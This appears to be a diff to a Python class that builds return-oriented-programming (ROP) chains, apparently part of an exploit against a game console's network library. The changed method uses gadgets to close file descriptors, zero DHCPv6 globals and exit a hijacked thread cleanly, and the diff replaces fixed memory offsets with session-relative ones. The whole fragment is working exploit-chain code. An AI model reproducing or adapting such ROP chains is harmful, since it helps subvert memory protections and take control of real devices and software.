@@ -378,12 +378,11 @@ class Rop:
         After this, sceNetAddrConfig6Start can reinitialize from scratch.
         NOTE: currently causes crash on "Test Internet Connection" — use halt=True instead."""
         LOAD = self.LC + LC_LOAD_RDI       # mov rax,[rdi]; ret
-        N_SIGNAL_EVENTLOOP = 0x205d0
-        N_THREAD_EXIT      = 0x1ba0
+        sh = N_SESSION_HEAD
 
         # Close 3 fds: load fd from global, store into close's RDI, call close
-        for fd_global in [0x65248, 0x6524c, 0x65250]:
-            self.pop_rdi(self.N + fd_global)
+        for fd_delta in [0x30, 0x34, 0x38]:
+            self.pop_rdi(self.N + sh + fd_delta)
             self.qw(LOAD)                   # RAX = fd value
             fd_slot = self.pos() + 8
             self.pop_rdi(0)
@@ -393,17 +392,17 @@ class Rop:
             self.pop_rdi(0)                 # patched with fd
             self.call_lk('close')
 
-        # Zero DHCPv6 globals: 0x65248 through 0x65270 (5 qwords)
+        # Zero DHCPv6 globals (5 qwords from session_head+0x30)
         self.pop_rax(0)
-        for off in [0x65248, 0x65250, 0x65258, 0x65260, 0x65268]:
-            self.pop_rdi(self.N + off)
+        for delta in [0x30, 0x38, 0x40, 0x48, 0x50]:
+            self.pop_rdi(self.N + sh + delta)
             self.store()
 
         # Release sync lock + exit thread
         self.align()
-        self.call_n(N_SIGNAL_EVENTLOOP)
+        self.call_n(_sn['signal_eventloop'])
         self.align()
-        self.call_n(N_THREAD_EXIT)
+        self.call_n(_sn['thread_exit'])
         self._has_ending = True
 
     def tcp_send(self, length):
